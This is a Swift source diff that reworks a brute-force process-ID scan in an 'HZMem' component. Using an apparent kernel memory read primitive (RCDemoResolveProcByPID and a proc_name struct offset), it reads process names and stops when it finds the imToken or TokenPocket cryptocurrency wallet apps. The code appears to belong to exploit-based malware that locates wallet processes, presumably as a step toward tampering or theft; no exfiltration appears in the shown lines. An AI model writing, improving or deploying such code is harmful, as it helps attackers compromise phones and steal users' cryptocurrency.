@@ -68,12 +68,13 @@ enum HZMem {
         let nameOff: UInt64 = UInt64(RCDemoCurrentLayout()?.pointee.proc_name ?? 0x55c)
         let selfPid = Int(getpid())
         let maxPid = max(24000, selfPid + 3000)
-        let startPid = min(maxPid, selfPid + 3000)
-        log(String(format: "HZMem: brute scan pid %d..1 (self=%d), layout proc_name offset=0x%llx", startPid, selfPid, nameOff))
+        log(String(format: "HZMem: brute zigzag self=%d range 1..%d, layout proc_name offset=0x%llx", selfPid, maxPid, nameOff))
         var resolved = 0
         var readOK = 0
+        var tried = 0
         var samples: [String] = []
-        for i in stride(from: startPid, through: 1, by: -1) {
+        func probe(_ i: Int) -> pid_t? {
+            tried += 1
             let pid = pid_t(i)
             var proc: UInt64 = 0
             if RCDemoResolveProcByPID(pid, &proc), proc != 0 {
@@ -87,17 +88,28 @@ enum HZMem {
                     readOK += 1
                     let nm = String(cString: buf)
                     let clean = nm.map { ($0.isASCII && $0.asciiValue! >= 0x20 && $0.asciiValue! < 0x7f) ? $0 : "_" }
-                    samples.append("\(i):" + String(clean))
+                    if samples.count < 600 { samples.append("\(i):" + String(clean)) }
                     let l = nm.lowercased()
                     if l == "token" || l.contains("imtoken") || l.contains("im.token") || l.contains("im token") || l.contains("tokenpocket") {
-                        log("HZMem: brute found pid=\(pid) proc=\(proc) name=\(nm)")
+                        log("HZMem: brute found pid=\(pid) proc=\(proc) name=\(nm) tried=\(tried)")
                         return pid
                     }
                 }
             }
-            if i % 250 == 0 { log("HZMem: brute scanned up to pid \(i)") }
+            if tried % 500 == 0 { log("HZMem: brute tried \(tried) pids (self=\(selfPid))") }
+            return nil
         }
-        log("HZMem: brute stats resolved=\(resolved) readOK=\(readOK) names=[\(samples.joined(separator: " | "))]")
+        var d = 0
+        while d <= maxPid {
+            let hi = selfPid + d
+            if hi <= maxPid { if let h = probe(hi) { return h } }
+            if d > 0 {
+                let lo = selfPid - d
+                if lo >= 1 { if let h = probe(lo) { return h } }
+            }
+            d += 1
+        }
+        log("HZMem: brute stats resolved=\(resolved) readOK=\(readOK) tried=\(tried) names=[\(samples.joined(separator: " | "))]")
         return -1
     }
 
